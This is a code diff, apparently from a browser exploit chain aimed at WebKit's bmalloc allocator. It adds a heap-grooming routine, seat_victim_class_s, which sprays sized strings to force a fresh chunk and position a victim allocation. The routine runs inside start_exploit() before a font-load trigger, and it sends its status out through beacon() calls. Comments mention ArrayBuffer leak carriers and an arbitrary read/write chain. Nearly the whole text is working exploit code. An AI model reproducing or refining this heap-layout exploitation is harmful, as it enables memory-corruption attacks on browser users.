@@ -158,6 +158,10 @@ let scan_started = false;
 let terminal = false;
 let victim_table = 0;
 
+// Additive computed-calibration seat (doc 14.22 §5). Retains the class-S spray
+// so bmalloc cannot recycle the forced fresh chunk before the victim lands.
+let calib_seat_pool = null;
+
 let early_winner = -1;
 let early_real_table = 0;
 let early_wrapper = 0;
@@ -2282,11 +2286,92 @@ function check_environment() {
   return true;
 }
 
+// bmalloc geometry (doc 14.22 §1): a 1 MB small chunk has 256 pages of 4096,
+// pages 0..2 are header+line-table+page-table, object storage begins at +0x3000.
+const CALIB_SMALL_PAGE = 4096;
+const CALIB_USABLE_PAGES = 253;
+const CALIB_CHUNK_OBJ_OFFSET = 0x3000;
+// Inline 8-bit StringImpl header; used to derive the class-S string length.
+// Tunable on-console via window.CALIB_STRING_LEN if the rounding is off.
+const CALIB_STRINGIMPL_HEADER = 16;
+
+function calib_num(name, dflt) {
+  const g = typeof globalThis !== 'undefined' ? globalThis : null;
+  if (g && typeof g[name] === 'number' && g[name] > 0) return g[name] >>> 0;
+  return dflt;
+}
+
+// Allocate one 8-bit StringImpl (FastMalloc) whose backing rounds to class S.
+function calib_make_class_s_string(len, tag) {
+  const arr = new Array(len);
+  for (let i = 0; i < len; i++) arr[i] = 0x41 + ((i + tag) & 0x3f);
+  return String.fromCharCode.apply(null, arr);
+}
+
+// Additive, toggleable computed-calibration seat (doc 14.22 §5). Forces a fresh
+// class-S bmalloc chunk, burns the low boundary band (k0), then returns so the
+// existing victim allocation lands at chunk+0x3000 + k0*S. Never throws; when
+// window.CALIB_COMPUTED === false it is a no-op and the chain matches arw.js.
+function seat_victim_class_s() {
+  if (typeof globalThis !== 'undefined' && globalThis.CALIB_COMPUTED === false) {
+    beacon('CALIB_SEAT', 'enabled=0');
+    return null;
+  }
+  // S = victim m_clients cell size. Evidence: the live calibration grid treats
+  // the victim table as an 0x50-byte cell (victim_table-0x10 is 0x50-aligned),
+  // so the FastMalloc size class is 80. Tunable via window.CALIB_S.
+  const S = calib_num('CALIB_S', 80);
+  const objectsPerPage = Math.floor(CALIB_SMALL_PAGE / S) || 1;
+  const objectsPerChunk = objectsPerPage * CALIB_USABLE_PAGES;
+  const k0 = calib_num('CALIB_K0', 2 * objectsPerPage);
+  const fillCount = calib_num('CALIB_FILL', objectsPerChunk);
+  const strLen = calib_num('CALIB_STRING_LEN', Math.max(1, S - CALIB_STRINGIMPL_HEADER));
+  const interiorOffset = CALIB_CHUNK_OBJ_OFFSET + k0 * S;
+
+  const pool = [];
+  calib_seat_pool = pool; // retain so the forced chunk is not recycled
+  let filled = 0,
+    burned = 0,
+    sprayOK = false;
+  try {
+    for (; filled < fillCount; filled++) pool.push(calib_make_class_s_string(strLen, filled));
+    for (; burned < k0; burned++) pool.push(calib_make_class_s_string(strLen, fillCount + burned));
+    sprayOK = true;
+  } catch (e) {
+    beacon('CALIB_SEAT_ERR', e.name + '|filled=' + filled + '|burned=' + burned);
+  }
+  beacon(
+    'CALIB_SEAT',
+    'enabled=1|S=' +
+      S +
+      '|opp=' +
+      objectsPerPage +
+      '|opc=' +
+      objectsPerChunk +
+      '|k0=' +
+      k0 +
+      '|fill=' +
+      fillCount +
+      '|strLen=' +
+      strLen +
+      '|interior=0x' +
+      interiorOffset.toString(16) +
+      '|sprayOK=' +
+      (sprayOK ? 1 : 0),
+  );
+  return { S, objectsPerPage, objectsPerChunk, k0, fillCount, strLen, interiorOffset, sprayOK };
+}
+
 function start_exploit() {
   if (started) return;
   started = true;
 
   beacon('LOAD_ENTER', 'arm=trigger');
+
+  // Seat the victim before the font load allocates the m_clients table. Gated by
+  // window.CALIB_COMPUTED (default on); the ArrayBuffer leak carriers and the
+  // existing calibration/fallback path are untouched.
+  seat_victim_class_s();
 
   try {
     document.fonts.load('1em a, x', 'AB').then(
